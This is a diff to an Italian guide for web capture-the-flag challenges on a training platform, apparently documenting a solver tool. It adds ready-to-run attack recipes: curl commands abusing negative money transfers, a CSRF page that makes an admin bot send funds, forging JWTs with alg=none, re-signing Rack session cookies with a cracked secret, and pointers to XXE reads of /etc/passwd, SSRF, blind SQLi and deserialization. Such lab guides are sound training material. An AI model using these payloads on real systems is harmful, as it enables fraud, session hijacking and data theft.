@@ -41,6 +41,21 @@ un certificato self-signed (`https://`) non è un problema.
 
 ---
 
+## Passo 0 — se la challenge ha un ALLEGATO (sorgente), leggilo PRIMA
+
+Molte challenge web danno in allegato il sorgente dell'app. Leggerlo è **analisi
+statica, non IA** (è lecito) e ti fa passare da *indovinare* a *sapere*:
+
+```bash
+./solver source PERCORSO_ALLEGATO   # zip / tar / cartella / file
+```
+
+Estrae (solo regex, legge lo zip in memoria, non esegue nulla): **flag** in chiaro o
+dov'è letta, **SECRET_KEY/JWT** (→ forgi il token), **schema PoW** (endswith/startswith),
+**rotte** e **nomi esatti dei campi**, **sink** pericolosi (SQL concatenato, `os.system`,
+`pickle`, `render_template_string`), e la **condizione che assegna la flag**. Poi ti dice
+quale attacco lanciare con quali parametri. Fai questo prima del triage black-box.
+
 ## Il metodo in 4 passi (leggi questo per primo)
 
 1. **Apri la challenge**, copia lo slug dall'URL (è la parte prima di `.challs.olicyber.it`) e
@@ -105,6 +120,60 @@ imposto `A="$U/buy.php"`; provo l'oggetto `id=2` (quello "premium") col prezzo a
   `name="..."` dei campi (→ `P`). Mettili nella variabile `# <-- adatta` indicata sopra il blocco.
 - **Più varianti:** i blocchi provano già più payload; se nessuno funziona, passa alla tipologia
   successiva della tabella.
+
+### Classi NON auto-risolvibili (il solver automatizza il massimo + ricetta meccanica)
+
+Quando l'automatico non trova la flag e la pista in cima è **"Logica di business / gate"**, sei
+in una classe che nessun tool non-IA chiude da solo. Il solver automatizza ciò che può e stampa
+una ricetta numerata; qui i passi meccanici copia-incolla.
+
+**Logica importi** (bank/shop/voting): il solver prova già negativo/zero/overflow/race e stampa la
+risposta del server per ognuno. Se blocca il bonifico **a te stesso**, registra un 2° conto e manda
+a quello un importo **negativo** (spesso accredita il mittente):
+
+```bash
+curl -s -c m.jar "$U/signup" --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -c m.jar "$U/login"  --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -b m.jar "$U/sendmoney" --data-urlencode 'to=IL_TUO_UTENTE' --data-urlencode 'amount=-1000' --data-urlencode 'description=x'
+```
+
+Race/doppia spesa: `./solver race '<url-form>'`.
+
+**Gate Proof-of-Work** (devi risolverlo prima di inviare il form): il solver riconosce `sha256`
+(nonce che *finisce*/*inizia* col prefisso, o hashcash) e lo risolve dal vivo. A mano, col prefisso
+di N hex che la pagina mostra:
+
+```bash
+PFX=abcde   # <-- il prefisso mostrato (cambia ogni volta: rileggilo)
+python3 -c "import hashlib,itertools
+for n in itertools.count():
+    if hashlib.sha256(str(n).encode()).hexdigest().endswith('$PFX'): print(n); break"
+```
+
+**OOB "un bot (admin) apre il tuo link"**: serve un tuo host che il bot raggiunga **in http** — se
+la challenge è `http://`, una pagina `https://` (tunnel) che posta verso http è **bloccata dal
+browser (mixed content)**. La CSRF (non la CSP) è la via: il bot è loggato, la tua pagina gli fa
+fare un'azione sensibile (bonifico) verso di te.
+
+*Nel LAB* (tu e il bot sulla stessa rete) — 3 passi:
+
+```bash
+# 1) pagina CSRF (metti CHALLENGE e il TUO utente). Prova piu' importi: il primo <= saldo passa.
+cat > index.html <<'EOF'
+<script>for (const a of [1000000,100000,10000,1000,100])
+  fetch("http://CHALLENGE/sendmoney",{method:"POST",mode:"no-cors",credentials:"include",
+    headers:{"Content-Type":"application/x-www-form-urlencoded"},
+    body:"to=IL_TUO_UTENTE&amount="+a+"&description=cv"});</script>
+EOF
+# 2) servila in http sul tuo IP di rete
+python3 -m http.server 8000
+# 3) (altro terminale) login + POW + invio URL, tutto in uno:
+./solver oob 'http://CHALLENGE/' http://TUO_IP_LAN:8000/
+```
+
+Quando il bot apre il link esegue il bonifico → ricontrolli il tuo saldo: la flag è lì.
+*Da casa* (dietro NAT) serve una **VPS** che serva lo stesso `index.html` **in http**; stesso
+`./solver oob` con l'URL http della VPS. Un tunnel **https** non va (mixed content).
 
 ---
 
@@ -292,15 +361,30 @@ curl -sk "$U/.git/logs/HEAD"
 
 ## 12. JWT / cookie firmato
 
-**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack) / `.` (Flask). Il blocco forgia un
-JWT `alg=none` (firma vuota) con `admin=true`. Se il server vuole una firma vera ma il secret è
-debole: `jwt_tool -C -d /usr/share/dict/words <token>` (JWT) oppure
-`flask-unsign --unsign --wordlist ...` e poi `--sign --cookie "{'admin':True}" --secret <trovato>`.
+**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack/Rails) / `payload.ts.sig` (Flask).
+
+**Automatico, senza tool esterni:** il solver cracca il secret da wordlist e riforgia la
+sessione (admin/ruolo) in stdlib. Se hai l'allegato, `source` passa il secret al forge:
+
+```bash
+./solver source ./allegato.zip        # pesca SECRET_KEY/secret dal sorgente
+./solver cookie "$U/"                  # cracca Rack/Flask e forgia la sessione -> flag
+```
+
+A mano — **JWT** `alg=none` (firma vuota):
 
 ```bash
 H=$(echo -n '{"alg":"none","typ":"JWT"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 B=$(echo -n '{"admin":true,"user":"admin"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 curl -sk -H "Authorization: Bearer $H.$B." "$U/" | grep -aoE 'flag\{[^}]*\}'
+```
+
+A mano — **Rack** `data--hmac` (SHA1) col secret trovato (`S`): ri-firma un payload a tua scelta.
+
+```bash
+S='secret_trovato'; D=$(printf '%s' '{"user":"admin"}' | base64 -w0)
+SIG=$(printf '%s' "$D" | openssl dgst -sha1 -hmac "$S" | awk '{print $2}')
+curl -sk -b "rack.session=$D--$SIG" "$U/" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 13. Timing (confronto char-by-char)
@@ -353,3 +437,21 @@ Se il login non passa, prima prova il **§3 (login bypass)** per entrare, poi ri
 - **Stego** (flag in un'immagine): `strings img`, `exiftool img`, `binwalk -e img`, `zsteg img.png`.
 - **Simon-says / protocollo**: fai *esattamente* ciò che dice la pagina (es. `curl --data 'gabibbo=angry' "$U/"`).
 - **Download a catena**: segui il token "successivo" di ogni blocco a piena velocità con un loop.
+
+## Scenari web non coperti → genera lo scheletro (`./solver scenari`)
+
+Se la tecnica non esce dall'analisi automatica, il solver ti crea uno **script-base guidato**
+(placeholder `<<<…>>>` da sostituire + commenti `# >>>` che spiegano i passi): lo adatti e lo lanci
+subito, senza dipendere da tool esterni. Da TUI: menu principale → **3** (SCENARI); da shell:
+`./solver scenari` (lista) poi `./solver scenari <n>`.
+
+| # | Scenario | Quando |
+|---|----------|--------|
+| 1 | Richiesta web su misura | replay/tamper di una richiesta qualsiasi (metodo, header, cookie, body) |
+| 2 | XXE | l'endpoint accetta XML → leggi `/etc/passwd`, `/flag`, sorgenti |
+| 3 | SSRF out-of-band | un parametro fa scaricare al server un URL che gli dai tu |
+| 4 | GraphQL | introspection dello schema + dump dei campi |
+| 5 | SQLi blind | estrazione char-by-char (boolean/time) con oracolo da adattare |
+| 6 | Race condition | stessa azione in parallelo (doppio riscatto, voto multiplo) |
+| 7 | CSRF / OOB (bot admin apre il tuo link) | pagina che fa agire il bot verso di te + ricetta lab |
+| 8 | Deserializzazione | placeholder richiesta + guida alla gadget chain |
